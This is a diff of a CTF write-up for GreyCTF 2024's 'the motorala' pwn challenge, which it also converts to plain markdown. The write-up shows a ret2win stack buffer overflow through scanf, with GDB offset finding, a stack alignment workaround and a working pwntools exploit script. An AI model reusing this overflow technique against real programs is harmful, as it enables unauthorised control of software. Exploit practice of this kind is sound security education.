@@ -13,13 +13,13 @@ categories:
 
 TL;DR - Buffer overflow allowing an overwrite of the return address to a vulnerable function. Simple ret2win challenge but with a stack alignment issue.
 
-<!-- more -->
-
 ## Investigating
 
 We're given a binary and a C source file again, looking at it we can see the following areas of interest:
 
-```c title="chall.c" hl_lines="21-25"
+**chall.c**
+
+```c
 ...
 void view_message() {
 	int fd = open("./flag.txt", O_RDONLY);
@@ -51,7 +51,9 @@ void login() {
 ...
 ```
 
-Pretty similar to the `#!c gets()` overflow, we can see `#!c scanf("%s", attempt)`, which is also vulnerable to buffer overflows. We can use the same technique to find the offset to the return address and overwrite it. To find the offset needed to get to the return address, we can use a cyclic pattern and GDB:
+**Highlighted lines:** 21-25
+
+Pretty similar to the `gets()` overflow, we can see `scanf("%s", attempt)`, which is also vulnerable to buffer overflows. We can use the same technique to find the offset to the return address and overwrite it. To find the offset needed to get to the return address, we can use a cyclic pattern and GDB:
 
 ```
 $ gdb -q chall
@@ -81,7 +83,7 @@ gef➤  pattern search $rsp
 
 ## Exploitation
 
-So what's next? Well, we need to figure out the address of `#!c view_message()` so we can simply get a flag print. Again, we can just do this in GDB:
+So what's next? Well, we need to figure out the address of `view_message()` so we can simply get a flag print. Again, we can just do this in GDB:
 
 ```
 gef➤  info func view_message
@@ -91,7 +93,7 @@ Non-debugging symbols:
 0x000000000040138e  view_message
 ```
 
-So we have the address `#!c 0x40138e` to jump to. So let's test this real quick in GDB (we'll format the address as little-endian since we're on an x86-64 system):
+So we have the address `0x40138e` to jump to. So let's test this real quick in GDB (we'll format the address as little-endian since we're on an x86-64 system):
 
 ```
 gef➤  run < <(python3 -c 'import sys; sys.stdout.buffer.write(b"A"*72 + b"\x8e\x13\x40")')
@@ -106,9 +108,11 @@ Recognizing it as potentially the last piece of evidence you have yet to find, y
 [#0] Id 1, Name: "chall", stopped 0x7ffff7e1a89b in buffered_vfprintf (), reason: SIGSEGV
 ```
 
-So something went wrong, we got a segfault. I was honestly stumped here for a bit, one of my friends tried the same thing and was puzzled as well. After messing around, they tried a different call method. Instead of jumping into the `#!c view_message()` function, they jumped to the existing call to the function inside the `#!c login()` function as seen here:
+So something went wrong, we got a segfault. I was honestly stumped here for a bit, one of my friends tried the same thing and was puzzled as well. After messing around, they tried a different call method. Instead of jumping into the `view_message()` function, they jumped to the existing call to the function inside the `login()` function as seen here:
 
-```c title="chall.c" hl_lines="12"
+**chall.c**
+
+```c
 ...
 void login() {
 	char attempt[0x30];
@@ -128,9 +132,11 @@ void login() {
 ...
 ```
 
+**Highlighted lines:** 12
+
 To find this address, we can use GDB again:
 
-```hl_lines="9"
+```text
 gef➤  disas login
 Dump of assembler code for function login:
 	0x000000000040149f <+0>:     endbr64
@@ -146,12 +152,16 @@ Dump of assembler code for function login:
 End of assembler dump.
 ```
 
-So instead of jumping to `#!c 0x40138e` (address of `#!c view_message()`), we can jump to `#!c 0x401540` instead. Testing this address locally worked, so let's put it all together:
+**Highlighted lines:** 9
 
-```python title="exploit.py"
+So instead of jumping to `0x40138e` (address of `view_message()`), we can jump to `0x401540` instead. Testing this address locally worked, so let's put it all together:
+
+**exploit.py**
+
+```python
 from pwn import *
 
-p = process('./chall') # (1)
+p = process('./chall') # [1]
 
 payload  = b'A' * 72     # fill stack until return address
 payload += p64(0x401540) # address of the call to view_message()
@@ -160,11 +170,11 @@ p.sendlineafter('PIN: ', payload)
 print(p.recvall().decode())
 ```
 
-1. To send the actual payload to the server we can replace this with `#!py remote('challs.nusgreyhats.org', 30211)`.
+1. To send the actual payload to the server we can replace this with `remote('challs.nusgreyhats.org', 30211)`.
 
 Let's run it and get the flag:
 
-```hl_lines="12"
+```text
 $ python exploit.py
 [+] Receiving all data: Done (609B)
 [*] Closed connection to challs.nusgreyhats.org port 30211
@@ -179,17 +189,22 @@ The once-elusive truth is now in your hands, but little do you know, the plot de
 grey{g00d_w4rmup_for_p4rt_2_hehe}
 ```
 
+**Highlighted lines:** 12
+
 And that's the flag!
 
-???+ quote "Post Challenge Thoughts"
-	After the competition, I checked to see if anyone else had similar issues. The author mentioned in the Discord:
-	> moto 1 has stack alignment issues, so you have to do an extra step of padding your payload with a single ret
-
-	Looking into the [official writeup](https://github.com/NUSGreyhats/greyctf24-challs-public/blob/main/quals/pwn/the-motorala/solution/solve.py), they did this by doing the following:
-	```python
-	payload  = b"A"*72       # fill stack until return address
-	payload += p64(0x40101a) # address to a ret in <_init>
-	payload += p64(0x40138e) # address of view_message()
-	```
-
-	Looking more into this on my own time, I found a pretty [good resource on stack alignment issues](https://ir0nstone.gitbook.io/notes/types/stack/return-oriented-programming/stack-alignment)
+> [!NOTE]
+> **Post Challenge Thoughts**
+>
+> After the competition, I checked to see if anyone else had similar issues. The author mentioned in the Discord:
+> > moto 1 has stack alignment issues, so you have to do an extra step of padding your payload with a single ret
+>
+> Looking into the [official writeup](https://github.com/NUSGreyhats/greyctf24-challs-public/blob/main/quals/pwn/the-motorala/solution/solve.py), they did this by doing the following:
+>
+> ```python
+> payload  = b"A"*72       # fill stack until return address
+> payload += p64(0x40101a) # address to a ret in <_init>
+> payload += p64(0x40138e) # address of view_message()
+> ```
+>
+> Looking more into this on my own time, I found a pretty [good resource on stack alignment issues](https://ir0nstone.gitbook.io/notes/types/stack/return-oriented-programming/stack-alignment)
